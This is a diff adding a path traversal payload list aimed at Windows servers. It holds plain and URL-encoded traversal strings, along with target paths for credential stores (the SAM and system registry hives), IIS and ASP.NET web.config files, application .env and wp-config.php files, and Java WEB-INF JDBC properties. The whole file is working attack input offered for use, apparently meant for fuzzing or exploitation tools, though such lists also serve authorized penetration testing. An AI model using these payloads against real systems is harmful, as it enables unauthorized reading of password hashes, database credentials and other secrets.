@@ -1,0 +1,48 @@
+# Path Traversal - Windows Sensitive Files
+# Basic traversal
+..\..\..\windows\win.ini
+..%5c..%5c..%5cwindows\win.ini
+..%2f..%2f..%2fwindows/win.ini
+....\\....\\....\\windows\win.ini
+..\..\..\boot.ini
+
+# System files
+C:\windows\win.ini
+C:\boot.ini
+C:\windows\system32\drivers\etc\hosts
+C:\windows\system32\config\sam
+C:\windows\repair\sam
+C:\windows\repair\system
+C:\windows\system32\config\regback\sam
+/windows/win.ini
+/boot.ini
+
+# IIS
+C:\inetpub\wwwroot\web.config
+C:\inetpub\logs\LogFiles\
+C:\windows\system32\inetsrv\config\applicationHost.config
+C:\Program Files\IIS Express\AppServer\applicationHost.config
+
+# Application configs
+C:\xampp\htdocs\config.php
+C:\wamp\www\wp-config.php
+C:\xampp\htdocs\.env
+c:\wamp64\www\.env
+
+# Web files
+..\..\..\WEB-INF\web.xml
+..\..\..\WEB-INF\classes\jdbc.properties
+..\..\..\WEB-INF\classes\application.properties
+..\..\..\WEB-INF\classes\applicationContext.xml
+
+# ASP.NET
+web.config
+..\web.config
+..\..\web.config
+..\..\..\web.config
+
+# Common absolute paths
+C:\windows\system32\cmd.exe
+C:\windows\system32\WindowsPowerShell\v1.0\powershell.exe
+C:\Program Files\
+C:\Program Files (x86)\
